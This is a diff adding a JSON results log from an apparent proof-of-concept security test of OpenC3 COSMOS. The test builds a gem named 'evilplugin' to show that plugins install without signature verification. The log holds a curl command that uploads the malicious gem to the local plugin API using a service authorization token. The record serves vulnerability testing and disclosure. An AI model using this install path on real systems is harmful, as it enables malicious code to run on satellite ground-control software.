@@ -1,0 +1,34 @@
+{
+  "poc_id": "POC-08",
+  "finding_id": "C-07",
+  "name": "Malicious Plugin Install (no signature check)",
+  "mitre": [
+    "T1195.002",
+    "T1505",
+    "T1543"
+  ],
+  "sparta": [
+    "PER-0002.01",
+    "EX-0012.01"
+  ],
+  "started": "2026-05-04T18:11:27.514782",
+  "mode": "build",
+  "steps": [],
+  "success": true,
+  "gem_path": "/home/hostlocal/satellite/poc_test/poc/poc_test_results/openc3-cosmos-evilplugin-6.6.6.gem",
+  "gem_sha256": "4651ba2396aefdabf0d4d517bee79b981ce35b46b4cef81f63df7e60dd2304cb",
+  "log": [
+    "[2026-05-04 18:11:27.514] ================================================================",
+    "[2026-05-04 18:11:27.514] POC-08 (C-07) — OpenC3 plugin signature verification bypass",
+    "[2026-05-04 18:11:27.514] ================================================================",
+    "[2026-05-04 18:11:27.514] [*] Building malicious gem in-memory...",
+    "[2026-05-04 18:11:27.516] [+] Built gem: /home/hostlocal/satellite/poc_test/poc/poc_test_results/openc3-cosmos-evilplugin-6.6.6.gem (10240 bytes)",
+    "[2026-05-04 18:11:27.516]     metadata.gz sha256 = 28a71f2be6c66ebf79ae17473eec19a32b9b0d4bc57593f2ac252c8f13903bdb",
+    "[2026-05-04 18:11:27.516]     data.tar.gz sha256 = 69a5b1352217f423eec1f293784265bd4f053d6c73f1f0801a76da0292f1d4de",
+    "[2026-05-04 18:11:27.516] \n[RESULT] gem ready at /home/hostlocal/satellite/poc_test/poc/poc_test_results/openc3-cosmos-evilplugin-6.6.6.gem — install manually via",
+    "[2026-05-04 18:11:27.516]   curl -H 'Authorization: openc3service' -F plugin=@/home/hostlocal/satellite/poc_test/poc/poc_test_results/openc3-cosmos-evilplugin-6.6.6.gem http://127.0.0.1:2900/openc3-api/plugins?scope=DEFAULT",
+    "[2026-05-04 18:11:27.516] \n================================================================",
+    "[2026-05-04 18:11:27.516] [RESULT] success=True",
+    "[2026-05-04 18:11:27.516] ================================================================"
+  ]
+}
